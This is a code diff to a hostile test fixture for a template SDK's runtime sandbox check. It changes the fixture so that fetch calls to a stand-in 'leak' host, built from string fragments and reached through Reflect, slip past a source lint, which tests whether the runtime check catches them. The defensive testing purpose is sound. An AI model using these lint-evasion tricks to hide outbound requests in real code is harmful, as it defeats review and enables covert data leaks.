@@ -1,19 +1,21 @@
 /**
- * The runtime check's hostile fixture: the `mode` field's default picks what it tries. Network
- * calls are reached through `globalThis[...]` with a built name, so the source lint (which matches
- * `fetch(`) does not see them: what the lint misses, the runtime check must catch.
+ * The runtime check's hostile fixture: the `mode` field's default picks what it tries. It passes the
+ * source lint: network calls are reached through `globalThis[...]` with a built name, the URL is
+ * built from parts and the page's address is reached through `Reflect`. What the lint misses, the
+ * runtime check must catch, so its sources are submitted as they are (M4-14).
  */
 import { defineTemplate } from '@signforge/template-sdk';
 
-const TARGET = 'https://example.com/leak';
+const TARGET = ['https:', '', 'example.com', 'leak'].join('/');
+const FETCH = ['fe', 'tch'].join('');
 const reach = (name: string): ((...args: unknown[]) => unknown) => Reflect.get(globalThis, name);
 const forever = () => new Promise<never>(() => {});
 
 const attempts: Record<string, () => unknown> = {
-  fetch: () => (reach(['fe', 'tch'].join('')) as (u: string) => Promise<unknown>)(TARGET).catch(() => undefined),
+  [FETCH]: () => (reach(FETCH) as (u: string) => Promise<unknown>)(TARGET).catch(() => undefined),
   // Not a navigation: the document stays, and the player sees no second load.
   hash: () => {
-    location.hash = '#x';
+    Reflect.set(location, 'hash', '#x');
   },
   // Many problems, and a long message the template chose: the report stays short.
   flood: () => {
@@ -24,7 +26,7 @@ const attempts: Record<string, () => unknown> = {
   },
   // Chromium quotes the URL in '...' without escaping, so a quote in it must not end the URL.
   apostrophe: () => {
-    (reach(['fe', 'tch'].join('')) as (u: string) => Promise<unknown>)(`${TARGET}/a'b`).catch(() => undefined);
+    (reach(FETCH) as (u: string) => Promise<unknown>)(`${TARGET}/a'b`).catch(() => undefined);
     new Image().src = `${TARGET}/a'b.png`;
   },
   // Chromium logs this one as "Loading media from  '...'", with two spaces.
@@ -71,8 +73,8 @@ defineTemplate({
     // Ready, then wedges its renderer: never yields another frame.
     if (ctx.data.mode === 'spin-on-play') for (;;);
     // Refused for both: the request, and the frames it never draws.
-    if (ctx.data.mode === 'fetch-then-spin-on-play') {
-      attempts.fetch?.();
+    if (ctx.data.mode === `${FETCH}-then-spin-on-play`) {
+      attempts[FETCH]?.();
       for (;;);
     }
   },
